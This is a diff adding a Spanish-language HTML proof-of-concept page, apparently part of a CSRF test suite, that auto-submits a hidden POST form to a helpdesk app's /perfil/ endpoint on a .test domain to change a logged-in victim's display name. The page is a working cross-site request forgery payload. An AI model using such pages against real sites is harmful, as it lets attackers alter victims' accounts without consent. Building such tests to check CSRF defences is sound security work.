@@ -1,0 +1,31 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF Perfil V1 - Formulario POST sobre /perfil/</title>
+</head>
+<body>
+<h1>Perfil V1: Formulario POST de nivel superior contra /perfil/</h1>
+<p>
+  Mismo patrón que V1 pero contra el endpoint de perfil
+  (<code>POST /perfil/</code>, campo <code>nombre_visible</code>). Si la
+  víctima tiene sesión activa y la comprobación CSRF está desactivada, su
+  nombre visible en la app cambiará al valor indicado sin que lo haya
+  escrito ella misma.
+</p>
+<p id="info"></p>
+<form id="f" method="post" action="https://helpdesk.test:8443/perfil/">
+  <input type="hidden" name="nombre_visible" id="campo-nombre" value="">
+</form>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var nombre = qs.get("nombre") || ("CSRF-" + Date.now());
+    document.getElementById("campo-nombre").value = nombre;
+    document.getElementById("info").textContent =
+      "Objetivo: nombre_visible -> \"" + nombre + "\" en https://helpdesk.test:8443/perfil/";
+    document.getElementById("f").submit();
+  })();
+</script>
+</body>
+</html>
